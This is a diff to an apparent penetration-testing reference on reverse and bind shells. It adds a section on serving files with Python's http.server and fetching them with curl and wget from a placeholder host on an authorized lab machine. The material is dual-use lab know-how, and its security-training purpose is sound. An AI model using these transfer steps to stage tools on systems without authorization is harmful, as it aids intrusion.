@@ -9,6 +9,31 @@ This reference organizes common reverse-shell and bind-shell patterns by interpr
 - `RPORT`: an approved port opened on the lab target
 - `10.10.10.10`: documentation-only example address; replace it with `LHOST`
 
+## Quick Python File Server
+
+From the directory containing the files you want to share, start a temporary HTTP server:
+
+```bash
+python3 -m http.server 8000
+```
+
+Download or open a file from another authorized lab machine:
+
+```bash
+curl -O http://SERVER_IP:8000/FILE_NAME
+wget http://SERVER_IP:8000/FILE_NAME
+```
+
+To make the server accessible only from the same machine:
+
+```bash
+python3 -m http.server 8000 --bind 127.0.0.1
+```
+
+Stop the server with `Ctrl+C` when the transfer is complete.
+
+> This works for transferring any file type, but it serves files as static content. It does not execute PHP, ASP.NET, Python, or other server-side scripts. Use it only for temporary file sharing in an authorized lab, and avoid serving a directory containing credentials or sensitive files.
+
 ## Shell Types
 
 | Type | Connection direction | Typical setup | Important exposure |
